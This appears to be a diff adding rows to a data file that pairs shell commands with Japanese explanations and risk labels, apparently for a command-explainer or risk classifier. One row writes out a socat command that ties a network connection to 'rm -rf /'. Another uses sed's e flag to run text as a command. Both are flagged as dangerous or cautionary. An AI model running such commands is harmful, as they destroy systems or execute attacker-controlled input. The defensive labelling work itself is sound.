+socat TCP:h:1 SYSTEM:"rm -rf /"	maybe	`h` のポート `1` とコマンド `rm -rf /` をつないで、データを流す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws ecs execute-command --cluster c --task t --interactive --command "ls -l"	read	タスク `t` のコンテナの中で、`ls -l` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	
+sed -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/x/y/e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。同じように、あと 21 個の編集が続く。その中で、`x` に合う部分を `y` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
